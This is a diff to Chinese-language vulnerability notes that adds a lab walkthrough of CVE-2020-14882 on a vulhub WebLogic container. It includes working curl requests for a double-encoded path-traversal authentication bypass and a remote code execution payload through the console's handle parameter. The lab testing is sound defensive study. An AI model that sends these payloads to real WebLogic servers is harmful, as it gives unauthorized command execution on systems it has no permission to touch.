@@ -13081,6 +13081,42 @@ CVE-2020-14882
 → 注意：直连返回 302 跳登录不代表没洞，要按编码后的路径再试
 ```
 
+## 实测：vulhub 12.2.1 上分两步验证
+
+环境：vulhub `weblogic/CVE-2020-14882`，控制台在 7001，启动要等 40 秒以上（`200` 之前一直是 `000`）。
+
+**第一步：确认未授权绕过成立**
+
+```bash
+$ curl -s -o /dev/null -w "%{http_code}\n" http://127.0.0.1:7001/console/console.portal
+302                                        # 正常访问控制台，被踢去登录页
+
+$ curl -s -o /dev/null -w "%{http_code}\n" \
+    "http://127.0.0.1:7001/console/css/%252e%252e%252fconsole.portal"
+200                                        # 同一条路径加穿越，直接进去了
+```
+
+`%252e%252e%252f` 是二次编码的 `../`——WAF 解一次就还原成字面量，Weblogic 再解一次就成了路径穿越。
+
+**第二步：借控制台的 handle 参数执行命令**
+
+```bash
+$ curl -s -o /dev/null -w "HTTP %{http_code}\n" --globoff \
+  "http://127.0.0.1:7001/console/css/%252e%252e%252fconsole.portal?_nfpb=true&_pageLabel=&handle=com.tangosol.coherence.mvel2.sh.ShellSession(%22java.lang.Runtime.getRuntime().exec(%27touch%20/tmp/success1%27);%22)"
+HTTP 200
+
+$ docker exec cve-2020-14882-weblogic-1 ls -l /tmp/success1
+-rw-r----- 1 oracle oracle 0 Dec  3 15:13 /tmp/success1
+```
+
+文件是容器内的 `oracle` 用户创建的——**这就是命令执行成功的硬证据**，不用反弹 shell 也能证明。
+
+**三个实测要点**：
+
+1. **302 → 200 是绕过的判据**。如果穿越那条也是 302，说明版本已修或编码层数不对。
+2. **`--globoff` 必须加**，URL 里有 `{}`、`()` 会被 curl 当成通配符展开，报 `bad range`。
+3. **验证用 `touch` 而不是反弹 shell**：一个文件生成即可证明 RCE，风险最小。
+
 ## 四、防御加固
 
 ```text
